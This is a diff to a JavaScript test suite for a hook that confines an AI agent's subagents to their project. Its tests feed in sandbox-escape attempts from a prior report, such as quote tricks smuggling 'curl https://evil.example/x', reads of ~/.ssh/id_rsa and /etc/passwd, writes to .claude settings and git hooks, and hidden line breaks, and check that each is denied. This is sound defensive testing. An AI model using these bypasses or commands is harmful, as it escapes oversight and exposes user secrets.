@@ -29,6 +29,7 @@ function sub(project, tool, toolInput, extra = {}, env = {}) {
 }
 const bash = (project, command, extra, env) => sub(project, 'Bash', { command }, extra, env);
 const ps = (project, command, extra, env) => sub(project, 'PowerShell', { command }, extra, env);
+const quote = (s) => `"${s}"`; // a path inside double quotes: single backslashes stay literal
 const reasonOf = (r) => JSON.parse(r.out).hookSpecificOutput.permissionDecisionReason;
 const allowed = (r, msg) => assert.equal(r.out.trim(), '', msg || `expected an allow, got: ${r.out} ${r.err}`);
 function denied(r, re, msg) {
@@ -199,11 +200,11 @@ test('confine on: shell commands', () => {
   denied(bash(p, 'cat ${HOME}/x'), /variables, substitutions or backticks/);
   denied(bash(p, 'GIT_DIR=/x git log'), /is not on isolation\.commands/);
   denied(bash(p, 'bash -c "git log"'), /is not on isolation\.commands/);
-  denied(bash(p, `cat ${path.join(out, 'f.txt')}`), /outside the project/);
-  denied(bash(p, `git log > ${path.join(out, 'o.txt')}`), /outside the project/);
-  denied(bash(p, `git log >${path.join(out, 'o.txt')}`), /outside the project/);
+  denied(bash(p, `cat ${quote(path.join(out, 'f.txt'))}`), /outside the project/);
+  denied(bash(p, `git log > ${quote(path.join(out, 'o.txt'))}`), /outside the project/);
+  denied(bash(p, `git log >${quote(path.join(out, 'o.txt'))}`), /outside the project/);
   denied(bash(p, 'git log\n'.repeat(0) + 'cat ~/.ssh/id_rsa'), /outside the project/);
-  allowed(bash(p, `cat ${path.join(p, 'a.txt')}`)); // an absolute path inside is fine
+  allowed(bash(p, `cat ${quote(path.join(p, 'a.txt'))}`)); // an absolute path inside is fine
   denied(bash(p, 'npm install'), /"npm install" is not on isolation\.commands/);
   const q = withConfig({ commands: ['git status'] });
   allowed(bash(q, 'git status -s'));
@@ -229,13 +230,13 @@ test('confine on: a path glued to an option, a here-string and a redirect', () =
   const out = outsideDir();
   const o = path.join(out, 'f.txt');
   const p = withConfig({});
-  denied(bash(p, `grep --file=${o} x`), /outside the project/);
-  denied(bash(p, `grep --file="${o}" x`), /outside the project/);
-  denied(bash(p, `git log --output=${o}`), /outside the project/);
-  denied(bash(p, `cat <<< ${o}`), /outside the project/);
-  denied(bash(p, `cat <${o}`), /outside the project/);
-  denied(bash(p, `cat a,${o}`), /outside the project/);
-  denied(bash(p, `cat a\n${o}`), /is not on isolation\.commands|outside the project/);
+  denied(bash(p, `grep --file=${quote(o)} x`), /outside the project/);
+  denied(bash(p, `grep --file=${quote(o)} x`), /outside the project/);
+  denied(bash(p, `git log --output=${quote(o)}`), /outside the project/);
+  denied(bash(p, `cat <<< ${quote(o)}`), /outside the project/);
+  denied(bash(p, `cat <${quote(o)}`), /outside the project/);
+  denied(bash(p, `cat a,${quote(o)}`), /outside the project/);
+  denied(bash(p, `cat a\n${quote(o)}`), /is not on isolation\.commands|outside the project/);
   allowed(bash(p, 'cat <<< "hello"'));
   allowed(bash(p, 'cat < README.md'));
   allowed(bash(p, 'git log --oneline > log.txt'));
@@ -265,9 +266,9 @@ test('confine on: extraDirs admits a directory', () => {
   const p = withConfig({ extraDirs: [extra] });
   allowed(sub(p, 'Read', { file_path: path.join(extra, 'f.txt') }));
   allowed(sub(p, 'Write', { file_path: path.join(extra, 'new.txt'), content: 'x' }));
-  allowed(bash(p, `cat ${path.join(extra, 'f.txt')}`));
+  allowed(bash(p, `cat ${quote(path.join(extra, 'f.txt'))}`));
   denied(sub(p, 'Read', { file_path: path.join(other, 'f.txt') }), /is outside the project/);
-  denied(bash(p, `cat ${path.join(other, 'f.txt')}`), /outside the project/);
+  denied(bash(p, `cat ${quote(path.join(other, 'f.txt'))}`), /outside the project/);
   const q = withConfig({ extraDirs: ['relative/dir'] }); // not absolute: invalid config, every call refused
   denied(sub(q, 'Read', { file_path: path.join(q, 'a.txt') }), /\.claude\/ghorc\.json is invalid/);
 });
@@ -281,7 +282,7 @@ test('confine on: a session in <root>/.claude/worktrees/w may write <root>/.clau
   allowed(sub(wt, 'Write', { file_path: path.join(wt, 'a.txt'), content: 'r' }));
   denied(sub(wt, 'Write', { file_path: path.join(root, 'main-file.txt'), content: 'r' }), /is outside the project/);
   denied(sub(wt, 'Write', { file_path: path.join(root, '.claude', 'other', 'r.md'), content: 'r' }), /is outside the project/);
-  allowed(bash(wt, `cat ${path.join(root, '.claude', 'ghorc-out', 'r.md')}`));
+  allowed(bash(wt, `cat ${quote(path.join(root, '.claude', 'ghorc-out', 'r.md'))}`));
 });
 
 test('confine on: invalid config denies every subagent call', () => {
@@ -301,8 +302,15 @@ test('confine on: invalid config denies every subagent call', () => {
   fs.writeFileSync(path.join(s, '.claude', 'ghorc.json'), '{ "isolation": { "subagents": "off", }');
   allowed(sub(s, 'Read', { file_path: path.join(outsideDir(), 'f.txt') }));
   // a wrong value for the key is an invalid config, which the check-config reports; the key is not "on"
-  const u = tmpProject({ isolation: { subagents: 'maybe' } });
-  allowed(sub(u, 'Read', { file_path: path.join(outsideDir(), 'f.txt') }));
+  // R10: any value but absent / "off" / false / null confines; the config is invalid, so every call is refused with T-B7
+  for (const v of ['maybe', 'ON', true, 1]) {
+    const u = tmpProject({ isolation: { subagents: v } });
+    denied(sub(u, 'Read', { file_path: path.join(u, 'a.txt') }), /\.claude\/ghorc\.json is invalid/, String(v));
+  }
+  for (const v of [false, null, 'off']) {
+    const u = tmpProject({ isolation: { subagents: v } });
+    allowed(sub(u, 'Read', { file_path: path.join(outsideDir(), 'f.txt') }), String(v));
+  }
 });
 
 test('confine on: an internal error denies', () => {
@@ -366,7 +374,7 @@ test('confine on (win32): drive letter case, slashes, trailing dots and dot segm
   allowed(sub(p, 'Read', { file_path: up(f) }));
   allowed(sub(p, 'Read', { file_path: f.replace(/\\/g, '/') }));
   allowed(sub(p, 'Read', { file_path: f.toUpperCase() }));
-  allowed(bash(p, `cat ${up(f)}`));
+  allowed(bash(p, `cat ${quote(up(f))}`));
   allowed(bash(p, `cat ${flip(f).replace(/\\/g, '/')}`));
   allowed(bash(p, `cat /${f[0].toLowerCase()}/${f.slice(3).replace(/\\/g, '/')}`)); // Git Bash spelling
   const out = outsideDir();
@@ -387,8 +395,265 @@ test('confine on (win32): drive letter case, slashes, trailing dots and dot segm
 
 test('confine on (posix): a Windows path in a command is never inside', { skip: WIN }, () => {
   const p = withConfig({});
-  denied(bash(p, 'cat C:\\Windows\\win.ini'), /outside the project/);
+  denied(bash(p, 'cat "C:\\Windows\\win.ini"'), /outside the project/);
   denied(bash(p, 'cat c:/x'), /outside the project/);
-  denied(bash(p, 'cat \\\\server\\share'), /outside the project/);
+  denied(bash(p, 'cat "\\\\server\\share"'), /outside the project/);
   allowed(bash(p, 'cat a/b.txt'));
+});
+
+// ---- round 2 (brief-b2): every hole of the first report, now denied; the words that must stay allowed ---------------------
+
+test('confine on: R1 expansion-like text, R2 a lone carriage return', () => {
+  const p = withConfig({});
+  const x = /may not use variables, substitutions or backticks/;
+  denied(bash(p, "git log --oneline \\'; curl https://evil.example/x; \\' 'x'"), x); // hole 1: \' ends nothing for bash
+  denied(bash(p, 'git log --oneline \\"; curl https://evil.example/x; \\" "x"'), x);
+  denied(bash(p, "cat $'\\057etc\\057passwd'"), x); // hole 3: ANSI-C quoting
+  denied(bash(p, 'cat $"x"'), x);
+  denied(bash(p, 'cat `pwd`/x'), x);
+  denied(bash(p, 'cat $1'), x);
+  denied(bash(p, 'cat $?'), x);
+  denied(bash(p, 'cat $$'), x);
+  denied(ps(p, 'git status\rInvoke-WebRequest https://x'), /is not on isolation\.commands/); // hole 2
+  denied(bash(p, 'git status\rcurl https://x'), /is not on isolation\.commands/);
+  allowed(bash(p, 'git status\r\ngit log')); // CR LF is one line break
+});
+
+test('confine on: R3 a word that starts with - is judged, R4 a single backslash or ~', () => {
+  const p = withConfig({});
+  denied(bash(p, 'grep -f/etc/passwd README.md'), /outside the project/); // hole 4
+  denied(bash(p, 'git log -o/etc/x'), /outside the project/);
+  denied(bash(p, 'git log --output=/etc/x'), /outside the project/);
+  denied(bash(p, 'git log -o~/x'), /outside the project/);
+  denied(ps(p, 'git status -C:\\Windows'), /outside the project/);
+  denied(ps(p, 'git status -Path:\\\\server\\share'), /outside the project/);
+  denied(bash(p, 'cat \\/etc/passwd'), /may not use variables, substitutions or backticks/); // hole 5 (an unquoted backslash, R15)
+  denied(bash(p, 'cat "\\/etc/passwd"'), /outside the project/); // a quoted backslash is a word that starts with one
+  denied(bash(p, "cat '\\Windows\\win.ini'"), /outside the project/);
+  denied(ps(p, 'cat \\Windows\\win.ini'), /outside the project/);
+  denied(ps(p, 'cat `C:\\Windows\\win.ini'), /may not use variables, substitutions or backticks/); // hole 6
+  denied(bash(p, 'cat ~'), /outside the project/);
+  denied(bash(p, 'cat ~root/x'), /outside the project/);
+  denied(bash(p, 'cat a=~/x'), /outside the project/);
+  allowed(bash(p, 'git log -n 5 --oneline --format=%h'));
+  allowed(bash(p, 'grep -n "foo" src/a.js'));
+});
+
+test('confine on: R5 relative words, links, a glob that reaches .., the working directory (T-B6c)', () => {
+  const out = outsideDir();
+  const p = withConfig({});
+  fs.symlinkSync(out, path.join(p, 'link'), WIN ? 'junction' : 'dir');
+  denied(bash(p, 'cat link/f.txt'), /outside the project/); // hole 7
+  denied(bash(p, 'cat link'), /outside the project/);
+  denied(bash(p, 'cat .*/f.txt'), /outside the project/);
+  denied(bash(p, 'cat ./.?/f.txt'), /outside the project/);
+  denied(bash(p, 'cat .[.]/f.txt'), /outside the project/);
+  allowed(bash(p, 'cat *.md'));
+  allowed(bash(p, 'cat src/*.cjs'));
+  const r = bash(p, 'cat passwd', { cwd: out });
+  denied(r, /^isolation\.subagents: the command's working directory .+ is outside the directories a subagent may use\.$/);
+  assert.ok(reasonOf(r).includes(out));
+  denied(ps(p, 'git status', { cwd: out }), /working directory/);
+  allowed(bash(p, 'git status', { cwd: path.join(p, 'sub') })); // a directory inside, that does not exist yet
+});
+
+test('confine on: R6 redirect targets and R7 the protected part of .claude (T-B2c), T-B2g, in tools and in words', () => {
+  const p = withConfig({});
+  const plugin = bareProject();
+  const env = { CLAUDE_PLUGIN_ROOT: plugin };
+  const c = /^isolation\.subagents: .+ is inside a \.claude directory \(or is \.mcp\.json\), which a subagent may not change outside ghorc-out and worktrees \(settings, hooks and skills there steer sessions\)\.$/;
+  const g = /is inside a \.git directory/;
+  denied(bash(p, `cat a > ${quote(path.join(plugin, 'hook.cjs'))}`, {}, env), /is in the plugin directory, which a subagent may read but not change/); // hole 8
+  denied(bash(p, 'cat a > .claude/ghorc.json'), c);
+  denied(bash(p, 'cat a >> .claude/settings.json'), c);
+  denied(bash(p, 'cat a > .mcp.json'), c);
+  denied(bash(p, 'cat a > .claude/worktrees/x/.claude/settings.json'), c);
+  denied(bash(p, 'cat a > .git/hooks/pre-commit'), g);
+  denied(bash(p, 'git log --output=.claude/ghorc.json'), c); // not a redirect, still a path word
+  denied(bash(p, 'cat .claude/settings.json'), c); // whatever the program is
+  denied(bash(p, 'cat .git/config'), g);
+  denied(bash(p, 'cat a > /dev/null &> x.txt >'), /redirect without a target/);
+  allowed(bash(p, 'git diff > out.patch'));
+  allowed(bash(p, 'git diff > .claude/ghorc-out/r.patch'));
+  allowed(bash(p, 'cat a > .claude/worktrees/x/a.txt'));
+  allowed(bash(p, 'git diff 2> /dev/null'));
+  // write tools: the same rule on the path of the call
+  denied(sub(p, 'Write', { file_path: path.join(p, '.claude', 'ghorc.json'), content: '{}' }), c);
+  denied(sub(p, 'Write', { file_path: path.join(p, '.claude', 'settings.json'), content: '{}' }), c);
+  denied(sub(p, 'Write', { file_path: path.join(p, '.CLAUDE', 'hooks', 'x.cjs'), content: 'x' }), c);
+  denied(sub(p, 'Write', { file_path: path.join(p, '.mcp.json'), content: '{}' }), c);
+  denied(sub(p, 'Write', { file_path: path.join(p, 'sub', '.mcp.json'), content: '{}' }), c);
+  denied(sub(p, 'Edit', { file_path: '.claude/skills/x/SKILL.md', old_string: 'a', new_string: 'b' }), c);
+  denied(sub(p, 'Write', { file_path: path.join(p, '.claude', 'worktrees', 'x', '.claude', 'settings.json'), content: '{}' }), c);
+  allowed(sub(p, 'Write', { file_path: path.join(p, '.claude', 'ghorc-out', 'r.md'), content: 'r' }));
+  allowed(sub(p, 'Write', { file_path: path.join(p, '.claude', 'worktrees', 'x', 'a.txt'), content: 'r' }));
+  allowed(sub(p, 'Write', { file_path: path.join(p, 'docs', 'a.md'), content: 'r' }));
+  allowed(sub(p, 'Read', { file_path: path.join(p, '.claude', 'settings.json') })); // reads stay allowed
+  allowed(sub(p, 'Read', { file_path: path.join(p, '.mcp.json') }));
+  allowed(sub(p, 'Grep', { pattern: 'x', path: path.join(p, '.claude') }));
+  // the memory root and the ghorc-out root of a linked worktree are roots of their own
+  const base = bareProject();
+  const transcript = path.join(base, '.claude', 'projects', 'slug', 'sess.jsonl');
+  allowed(sub(p, 'Write', { file_path: path.join(path.dirname(transcript), 'memory', 'm.md'), content: 'r' }, { transcript_path: transcript }));
+  const root = bareProject();
+  const wt = path.join(root, '.claude', 'worktrees', 'w');
+  fs.mkdirSync(path.join(wt, '.claude'), { recursive: true });
+  fs.writeFileSync(path.join(wt, '.claude', 'ghorc.json'), JSON.stringify({ isolation: ON }));
+  allowed(sub(wt, 'Write', { file_path: path.join(root, '.claude', 'ghorc-out', 'r.md'), content: 'r' }));
+  denied(sub(wt, 'Write', { file_path: path.join(wt, '.claude', 'settings.json'), content: '{}' }), c);
+});
+
+test('confine on: R8 path fields at any depth, any case, in arrays, file: values; R9 patterns with braces', () => {
+  const out = outsideDir();
+  const o = path.join(out, 'f.txt');
+  const p = withConfig({});
+  const { pathToFileURL } = require('node:url');
+  const x = /is outside the project/;
+  denied(sub(p, 'Read', { filepath: o }), x); // hole 11
+  denied(sub(p, 'Read', { FILE_PATH: o }), x);
+  denied(sub(p, 'Read', { opts: { file_path: o } }), x);
+  denied(sub(p, 'Read', { a: [{ b: { workDir: o } }] }), x);
+  denied(sub(p, 'Read', { paths: [path.join(p, 'a.txt'), o] }), x);
+  denied(sub(p, 'Read', { path: pathToFileURL(o).href }), x);
+  denied(sub(p, 'Read', { path: 'file://' }), x); // a file: URL that cannot be decoded
+  denied(sub(p, 'Read', { path: 'file://server/share/x' }), x);
+  denied(sub(p, 'Read', { file_path: '~/.ssh/id_rsa' }), x); // hole 10
+  denied(sub(p, 'Read', { file_path: '~' }), x);
+  denied(sub(p, 'Read', { file_path: '\\Windows\\win.ini' }), x);
+  denied(sub(p, 'Write', { file_path: ` ${o}`, content: 'x' }), x); // R13: a blank in front may be trimmed by the tool
+  denied(sub(p, 'Read', { file_path: `${path.join(p, 'a.txt')} ` }), x);
+  allowed(sub(p, 'Read', { path: pathToFileURL(path.join(p, 'a.txt')).href }));
+  allowed(sub(p, 'Read', { paths: [path.join(p, 'a.txt'), 'b.txt'], note: o }));
+  for (const pattern of ['{../x,y}/*', '{/etc,y}/*', 'a/{b,..}/c', '{a,~}/x', '{a,C:/x}/y', '(../x|y)/*', 'a\\..\\b', '{a,\\etc}/*']) {
+    denied(sub(p, 'Glob', { pattern }), /reaches outside the project/, `Glob ${pattern}`); // hole 12
+    denied(sub(p, 'Grep', { pattern: 'x', glob: pattern }), /reaches outside the project/, `Grep ${pattern}`);
+  }
+  allowed(sub(p, 'Glob', { pattern: 'src/**/*.{cjs,js}' }));
+  allowed(sub(p, 'Glob', { pattern: '{a,b}/*.md' }));
+  allowed(sub(p, 'Grep', { pattern: '(../x|y)', glob: '*.js' })); // the regex is not a path
+});
+
+test('confine on: R10 an unreadable config confines, R11 checks.fast is split like a command', () => {
+  const p = tmpProject(null);
+  fs.mkdirSync(path.join(p, '.claude', 'ghorc.json'), { recursive: true }); // exists, cannot be read as a file
+  assert.ok(isDeny(sub(p, 'Read', { file_path: path.join(outsideDir(), 'f.txt') })));
+  assert.ok(isDeny(sub(p, 'WebFetch', { url: 'https://example.com' })));
+  const f = withConfig({}, { checks: { fast: 'npm test && npm run lint' } });
+  allowed(bash(f, 'npm test'));
+  allowed(bash(f, 'npm run lint'));
+  allowed(bash(f, 'npm test && npm run lint -- --fix'));
+  denied(bash(f, 'npm test && npm install'), /"npm install" is not on isolation\.commands/);
+  denied(bash(f, 'npm test && npm'), /is not on isolation\.commands/);
+  const only = withConfig({ commands: ['git status'] }, { checks: { fast: 'npm test; npm run lint' } });
+  allowed(bash(only, 'npm run lint'));
+  denied(bash(only, 'git log'), /is not on isolation\.commands/);
+});
+
+test('confine on: R12 words that must stay allowed (the default config)', () => {
+  const p = withConfig({});
+  for (const c of [
+    'git commit -m "fix: a/b and c"',
+    'git log main..feature',
+    'git show HEAD~3:src/a.js',
+    'grep -n "foo" src/a.js',
+    'git diff -- src',
+    'ls',
+    'head -5 README.md',
+    'git diff > out.patch',
+    'git diff > .claude/ghorc-out/r.patch',
+    'git log --oneline -3 | head -5',
+    'git log --format="%h %s" -n 3',
+    'git add -A',
+    'git restore --staged src/a.js',
+    'cat docs/x.md',
+    'cat "docs/a b.md"',
+  ]) {
+    allowed(bash(p, c), c);
+  }
+  if (WIN) {
+    allowed(ps(p, 'cat docs\\x.md'));
+    allowed(ps(p, 'git diff -- src\\a.js'));
+    denied(bash(p, 'cat docs\\x.md'), /may not use variables, substitutions or backticks/); // R15: an unquoted backslash
+  }
+});
+
+test('confine on: R12 the false denies stay (git show HEAD@{1}, a here-document commit message)', () => {
+  const p = withConfig({});
+  denied(bash(p, 'git show HEAD@{1}'), /outside the project|is not on isolation\.commands/);
+  denied(bash(p, 'git commit -m "$(cat <<EOF\nmsg\nEOF\n)"'), /may not use variables, substitutions or backticks/);
+});
+
+test('confine on: R14 the loaded default config denies rg --pre=./x.sh README.md', () => {
+  const p = withConfig({});
+  denied(bash(p, 'rg --pre=./x.sh README.md'), /^isolation\.subagents: "rg --pre=\.\/x\.sh README\.md" is not on isolation\.commands/);
+  denied(bash(p, 'git grep -e x'), /is not on isolation\.commands/);
+  denied(bash(p, 'sort -o x.txt y.txt'), /is not on isolation\.commands/);
+  denied(bash(p, 'uniq a b'), /is not on isolation\.commands/);
+  allowed(bash(p, 'hc send --help'));
+});
+
+test('confine on: R15 words are built the way the shell builds them', () => {
+  const p = withConfig({});
+  denied(bash(p, 'cat .""./.""./etc/passwd'), /outside the project/);
+  denied(bash(p, "cat .''./.''./etc/passwd"), /outside the project/);
+  denied(bash(p, 'cat ."."/."."/etc/passwd'), /outside the project/);
+  denied(bash(p, 'cat .\\./.\\./etc/passwd'), /may not use variables, substitutions or backticks/);
+  denied(bash(p, 'cat ""/etc/x'), /outside the project/);
+  denied(bash(p, 'cat a"b"\'c\'/../../x'), /outside the project/);
+  denied(bash(p, 'cat "a"b/../../x'), /outside the project/);
+  denied(bash(p, "cat '..'/'..'/x"), /outside the project/);
+  denied(bash(p, 'cat ."."/etc'), /outside the project|is not inside/);
+  denied(ps(p, 'cat .""./.""./etc/passwd'), /outside the project/);
+  allowed(bash(p, 'cat "docs/a b.md"'));
+  allowed(bash(p, 'git commit -m "it\'s \\\\ ok"'));
+  allowed(bash(p, "git commit -m 'it\\ ok'")); // a backslash inside single quotes is literal
+  allowed(bash(p, 'git commit -m "say \\\\ twice"'));
+  allowed(bash(p, 'cat a"b"\'c\'.txt'));
+  if (WIN) {
+    allowed(bash(p, `cat ${quote(path.join(p, 'a.md'))}`));
+    allowed(bash(p, 'cat "docs\\x.md"')); // inside double quotes a lone backslash is literal
+    denied(bash(p, 'cat docs\\x.md'), /may not use variables, substitutions or backticks/);
+    allowed(ps(p, 'cat docs\\x.md')); // PowerShell: a backslash is literal everywhere
+    allowed(ps(p, `cat "${path.join(p, 'a.md')}"`));
+    denied(ps(p, 'cat ..\\..\\x'), /outside the project/);
+  }
+});
+
+test('confine on: R16 every path word of a command is inside a writable root; the plugin directory is read by tools only', () => {
+  const plugin = bareProject();
+  fs.writeFileSync(path.join(plugin, 'README.md'), 'plugin');
+  const p = withConfig({});
+  const env = { CLAUDE_PLUGIN_ROOT: plugin };
+  const r = /^isolation\.subagents: .+ is in the plugin directory, which a subagent may read but not change\.$/;
+  denied(bash(p, `git diff --output=${quote(path.join(plugin, 'x.cjs'))}`, {}, env), r);
+  denied(bash(p, `git diff --output=${quote(path.join(plugin, 'hooks', 'x.cjs'))}`, {}, env), r);
+  denied(bash(p, `pdftotext a.pdf ${quote(path.join(plugin, 'x.txt'))}`, {}, env), r);
+  denied(bash(p, `pdftoppm -png a.pdf ${quote(path.join(plugin, 'img'))}`, {}, env), r);
+  denied(bash(p, `cat ${quote(path.join(plugin, 'README.md'))}`, {}, env), r);
+  denied(bash(p, `cat a > ${quote(path.join(plugin, 'x.txt'))}`, {}, env), r);
+  denied(ps(p, `git diff --output=${quote(path.join(plugin, 'x.cjs'))}`, {}, env), r);
+  allowed(sub(p, 'Read', { file_path: path.join(plugin, 'README.md') }, {}, env));
+  allowed(sub(p, 'Glob', { pattern: '*.md', path: plugin }, {}, env));
+  allowed(sub(p, 'Grep', { pattern: 'plugin', path: plugin }, {}, env));
+  denied(sub(p, 'Write', { file_path: path.join(plugin, 'x.txt'), content: 'x' }, {}, env), r);
+  allowed(bash(p, 'pdftotext a.pdf a.txt', {}, env));
+});
+
+test('confine on: R13 found in the second hunt: Unicode line breaks and providers in PowerShell, drive-relative paths', () => {
+  const p = withConfig({});
+  denied(ps(p, `git status${String.fromCharCode(0x2028)}curl https://x`), /is not on isolation\.commands/);
+  denied(ps(p, `git status${String.fromCharCode(0x2029)}curl https://x`), /is not on isolation\.commands/);
+  denied(ps(p, 'git status\u0085curl https://x'), /is not on isolation\.commands/);
+  for (const w of ['env:PATH', 'Env:\\GITHUB_TOKEN', 'env:', 'HKLM:\\SOFTWARE', 'Variable:x', 'cert:\\CurrentUser\\My', 'Microsoft.PowerShell.Core\\Registry::HKEY_LOCAL_MACHINE']) {
+    denied(ps(p, `cat ${w}`), /outside the project/, w);
+  }
+  allowed(ps(p, 'git show HEAD:README.md'));
+  allowed(ps(p, 'git commit -m "env: a note"'));
+  if (WIN) {
+    denied(bash(p, 'cat c:f.txt'), /outside the project/);
+    denied(bash(p, 'cat C:'), /outside the project/);
+    denied(sub(p, 'Read', { file_path: 'c:f.txt' }), /outside the project/);
+    denied(bash(p, 'git commit -m "a: b"'), /outside the project/); // known false deny: a one-letter word before a colon is a drive
+    allowed(bash(p, 'git commit -m "ab: c"'));
+  }
 });
